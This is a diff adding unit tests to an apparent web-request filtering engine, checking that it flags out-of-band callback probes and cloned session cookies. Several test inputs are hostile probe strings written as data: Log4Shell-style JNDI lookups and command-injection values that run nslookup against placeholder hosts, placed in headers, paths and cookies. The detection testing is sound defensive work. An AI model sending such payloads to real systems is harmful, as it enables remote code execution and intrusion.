@@ -6,6 +6,7 @@ assignment, and request-smuggling probes.
 """
 import base64
 import json
+import time
 import unittest
 
 from oluso.engine import Engine, object_id
@@ -117,6 +118,7 @@ class PathVariantTests(EngineTestCase):
 
 
 LABEL = "d4r1tkqe0h7v2m9c3b5a" + "ybndrfg8ejkmc"  # 20 base32hex characters, then 13 z-base-32 characters
+HASHED = "v3b9d1c7e5a4f8b6d2c1e9a7b4c6d8e1f"  # a v and an MD5 hash, as some build tools name files
 
 
 class CallbackShapeTests(unittest.TestCase):
@@ -143,6 +145,69 @@ class CallbackShapeTests(unittest.TestCase):
         for body in bodies:
             with self.subTest(body=body):
                 self.assertNotIn("oob_callback_shape", keys(req("/api/profile", method="POST", body=body)))
+
+    def test_hashed_file_names_are_not_callbacks(self):
+        for name in ("functions.js", "global-head.min.js", "nav_menu.js", "main.css.map", "min", "bundle", "scss",
+                     "webmanifest", "heic", "vue", "js.br", "lib@2.js", "js.LICENSE", "mkv", "tar.gz", "yml", "dat",
+                     "3", "a.12"):
+            with self.subTest(name=name):
+                self.assertEqual(keys(req(f"/static/{HASHED}.{name}")), set())
+                beacon = json.dumps({"slowest": f"https://static.example.com/js/{HASHED}.{name}?v=2"})
+                self.assertEqual(keys(req("/rum", method="POST", body=beacon)), set())
+                self.assertEqual(keys(req("/f.woff2", headers=chrome_headers(
+                    Referer=f"https://app.example.com/{HASHED}.{name}"))), set())
+        for label in (HASHED[1:] + "s", HASHED[1:] + "4"):  # a thumbnail's size after the hash
+            with self.subTest(label=label):
+                self.assertEqual(keys(req(f"/thumbs/{label}.jpg")), set())
+
+    def test_a_file_name_after_the_hostname_hides_nothing(self):
+        for query in (f"url=https%3A%2F%2F{LABEL}.example.net%2Fmain.js", f"host={LABEL}.example.net%00.png",
+                      f"host={LABEL}.example.net%3F.css", f"host={LABEL}.example.net%23.js",
+                      f"host={LABEL}.example.net:80",
+                      f"host={LABEL}.example.zip", f"host={LABEL}.example.mov", f"host={LABEL}.js.example.net",
+                      f"host={LABEL}.example.net.", f"host=a;nslookup+{LABEL}.example.net"):
+            with self.subTest(query=query):
+                self.assertIn("oob_callback_shape", keys(req("/preview", query=query)))
+        for path in (f"/proxy/{LABEL}.example.net/logo.png", f"/$%7Bjndi:ldap:%2F%2F{LABEL}.example.net%2Fa%7D"):
+            with self.subTest(path=path):
+                self.assertIn("oob_callback_shape", keys(req(path)))
+        # An app that serves /favicon/<host>.png drops the extension and fetches the host, on any domain.
+        for domain in ("com", "net", "io", "dev", "xyz", "co.uk"):
+            for extension in ("png", "ico", "js", "json", "php"):
+                with self.subTest(domain=domain, extension=extension):
+                    self.assertIn("oob_callback_shape", keys(req(f"/favicon/{LABEL}.example.{domain}.{extension}")))
+                    self.assertIn("oob_callback_shape", keys(req("/thumb", query=(
+                        f"src=http%3A%2F%2F{LABEL}.example.{domain}.{extension}"))))
+
+    def test_in_a_header(self):
+        for name, value in (("Referer", f"http://{LABEL}.example.net/ref"),
+                            ("X-Forwarded-Host", f"{LABEL}.example.net"),
+                            ("X-Api-Version", "${jndi:ldap://" + LABEL + ".example.net/a}"),
+                            ("From", f"root@{LABEL}\u3002example.net"),
+                            ("From", f"root@{LABEL[:9]}\u00ad{LABEL[9:]}.example.net"),
+                            ("Referer", f"https://app.example.com/?u=http%3A%2F%2F{LABEL}.example.net%2F"),
+                            ("Referer", f"https://app.example.com/?u=http%253A%252F%252F{LABEL}.example.net%252F"),
+                            ("Referer", f"https://{LABEL}%2Eexample.net/")):
+            with self.subTest(name=name, value=value):
+                self.assertIn("oob_callback_shape", keys(req("/", headers=chrome_headers(**{name: value}))))
+
+    def test_in_a_cookie(self):
+        for value in (f"http://{LABEL}.example.net/", f"http%3A%2F%2F{LABEL}.example.net%2F",
+                      f"http%253A%252F%252F{LABEL}.example.net", f"`nslookup {LABEL}.example.net`",
+                      f"nslookup+{LABEL}.example.net", f"a%40{LABEL}\u3002example.net"):
+            with self.subTest(value=value):
+                self.assertIn("oob_callback_shape", keys(req("/", headers=chrome_headers(Cookie=f"a=1; next={value}"))))
+        # A signed cookie is a random token, a dot, and a signature, which can have the shape by chance.
+        for value in (f"{LABEL}.c2lnbmF0dXJl", f"s%3A{LABEL}.c2lnbmF0dXJl", f"1|{LABEL}.c2ln", f"//{HASHED}.c2ln"):
+            with self.subTest(value=value):
+                self.assertEqual(keys(req("/", headers=chrome_headers(Cookie=f"a=1; sid={value}"))), set())
+
+    def test_many_labels_are_read_in_linear_time(self):
+        started = time.perf_counter()
+        for body in ((LABEL + ".") * 1800 + "js", LABEL + ".a" * 30000 + ".js", LABEL + "." + "a" * 60000 + ".js!"):
+            keys(req("/api/profile", method="POST", body=body))
+            keys(req("/", headers=chrome_headers(Referer="%2525" + body, Cookie="a=//" + body)))
+        self.assertLess(time.perf_counter() - started, 3.0)
 
 
 class TokenTests(EngineTestCase):
@@ -531,6 +596,88 @@ class SessionCloneTests(unittest.TestCase):
         self.engine.decide(req("/account", headers=chrome_headers(Cookie="sessionid=s1")))
         script = {"User-Agent": "python-requests/2.32.3", "Cookie": "sessionid=s2"}
         self.assertEqual(self.engine.decide(req("/account", headers=script)).limits, [])
+
+    def test_a_key_that_ends_in_a_star_covers_a_cookie_named_for_each_site(self):
+        self.engine = Engine(load_policy({**self.POLICY, "session_keys": ["wordpress_logged_in_*"]}), rulepack(),
+                             clock=lambda: 1_800_000_000.0)
+        browser = chrome_headers(Cookie="theme=dark; wordpress_logged_in_0a1b=ada")
+        script = {"User-Agent": "python-requests/2.32.3"}
+        self.assertEqual(self.engine.decide(req("/account", headers=browser)).limits, [])
+        for cookie in ("wordpress_test_cookie=ada", "wordpress_logged_in=ada", "x_wordpress_logged_in_0a1b=ada",
+                       "wordpress_logged_in_0a1b=grace"):
+            with self.subTest(cookie=cookie):
+                self.assertEqual(self.engine.decide(req("/account", headers={**script, "Cookie": cookie})).limits, [])
+        # A header isn't a cookie, and junk copies of the cookie don't hide the real one.
+        self.assertEqual(self.engine.decide(req("/account", headers={
+            **script, "wordpress_logged_in_0a1b": "ada"})).limits, [])
+        junk = "; ".join(f"wordpress_logged_in_0a1b=junk{i}" for i in range(12))
+        for cookie in ("Wordpress_Logged_In_0a1b=ada", f"{junk}; wordpress_logged_in_0a1b=ada",
+                       f"wordpress_logged_in_0a1b=ada; {junk}"):
+            with self.subTest(cookie=cookie[:40]):
+                fresh = Engine(self.engine.policy, rulepack(), clock=lambda: 1_800_000_000.0)
+                fresh.decide(req("/account", headers=browser))
+                self.assertEqual(fresh.decide(req("/account", headers={**script, "Cookie": cookie})).limits,
+                                 ["session-clone"])
+
+    def test_made_up_cookies_beside_the_real_one_cant_hide_a_session(self):
+        # Django reads the last copy of a cookie and PHP the first, so the real one can be either, under any name that
+        # matches. A browser holds one or two such cookies, so with more than 8 names the request is stopped instead.
+        script = {"User-Agent": "python-requests/2.32.3"}
+
+        def junk(count, name="wp_in_z{}", start=0):
+            return [name.format(n) + f"=junk{n}" for n in range(start, start + count)]
+        cases = [("wp_in_*", "wp_in_0a1b=ada", cookies, limits, signals) for cookies, limits, signals in (
+            (junk(7) + ["wp_in_0a1b=ada"], True, False), (["wp_in_0a1b=ada"] + junk(7), True, False),
+            (["wp_in_0a1b=ada", "wp_in_0a1b=x"] + junk(7), True, False),
+            (junk(7) + ["wp_in_0a1b=x", "wp_in_0a1b=ada"], True, False),
+            (junk(8) + ["wp_in_0a1b=ada"], False, True), (["wp_in_0a1b=ada"] + junk(8), True, True),
+            (junk(40) + ["wp_in_0a1b=ada"], False, True))]
+        # A key with a full name has spellings too, and only PHP reads them all as one cookie.
+        cases += [("wp_sid", "wp_sid=ada", junk(9, "wp.sid") + ["wp_sid=ada"] + junk(1, "wp.sid", 9), True, False),
+                  ("wp_sid", "wp_sid=ada", ["wp_sid=x", "wp_sid=ada"] + junk(9, "other{}"), True, False)]
+        for key, real, cookies, caught, padded in cases:
+            with self.subTest(key=key, cookies="; ".join(cookies)[:60]):
+                engine = Engine(load_policy({**self.POLICY, "session_keys": [key]}), rulepack(),
+                                clock=lambda: 1_800_000_000.0)
+                engine.decide(req("/account", headers=chrome_headers(Cookie=real)))
+                d = engine.decide(req("/account", headers={**script, "Cookie": "; ".join(cookies)}))
+                self.assertEqual("session-clone" in d.limits, caught)
+                self.assertEqual("session_padding" in {s.key for s in d.signals}, padded)
+                self.assertEqual(d.verdict, "block")
+
+    def test_many_cookies_under_other_names_or_with_no_value_are_no_padding(self):
+        engine = Engine(load_policy({**self.POLICY, "session_keys": ["wp_in_*", "sid"]}), rulepack(),
+                        clock=lambda: 1_800_000_000.0)
+        for cookies in ([f"pref_{n}=1" for n in range(30)], [f"wp_in_{n}=" for n in range(30)],
+                        [f"wp_in_{n}=a{n}" for n in range(8)] + ["sid=1"], [f"sid={n}" for n in range(30)]):
+            with self.subTest(cookies=cookies[:2]):
+                d = engine.decide(req("/account", headers=chrome_headers(Cookie="; ".join(cookies))))
+                self.assertEqual((d.verdict, d.signals), ("allow", []))
+
+    def test_a_cookie_counts_under_each_spelling_that_php_reads_as_the_same_one(self):
+        for key in ("wordpress_logged_in_*", "wordpress_logged_in_0a1b"):
+            pol = load_policy({**self.POLICY, "session_keys": [key]})
+            for cookie, same in (("wordpress.logged_in_0a1b=ada", True), ("wordpress logged in 0a1b=ada", True),
+                                 ("wordpress[logged_in_0a1b=ada", True), ("wordpress_logged_in_0a1b=%61da", True),
+                                 ("wordpress_logged_in_0a1b=%2561da", False), ("wordpress-logged_in_0a1b=ada", False),
+                                 ("wordpress_logged_in_0a1b=a+da", False), ("wordpress_logged_in_0a1b=%zzada", False)):
+                with self.subTest(key=key, cookie=cookie):
+                    engine = Engine(pol, rulepack(), clock=lambda: 1_800_000_000.0)
+                    engine.decide(req("/account", headers=chrome_headers(Cookie="wordpress_logged_in_0a1b=ada")))
+                    d = engine.decide(req("/account", headers={"User-Agent": "python-requests/2.32.3",
+                                                               "Cookie": cookie}))
+                    self.assertEqual(d.limits, ["session-clone"] if same else [])
+        # A header isn't decoded, because no app decodes one.
+        engine = Engine(load_policy({**self.POLICY, "session_keys": ["authorization"]}), rulepack(),
+                        clock=lambda: 1_800_000_000.0)
+        engine.decide(req("/account", headers=chrome_headers(Authorization="Bearer abc")))
+        self.assertEqual(engine.decide(req("/account", headers={"User-Agent": "python-requests/2.32.3",
+                                                                "Authorization": "Bearer %61bc"})).limits, [])
+
+    def test_a_star_goes_only_at_the_end_of_a_session_key(self):
+        for name in ("*", "wordpress_*_in", "*session", "a**"):
+            with self.subTest(name=name), self.assertRaises(PolicyError):
+                load_policy({**self.POLICY, "session_keys": [name]})
 
     def test_the_session_value_is_never_stored(self):
         self.engine.decide(req("/account", headers=chrome_headers(Cookie="sessionid=abc123secret")))
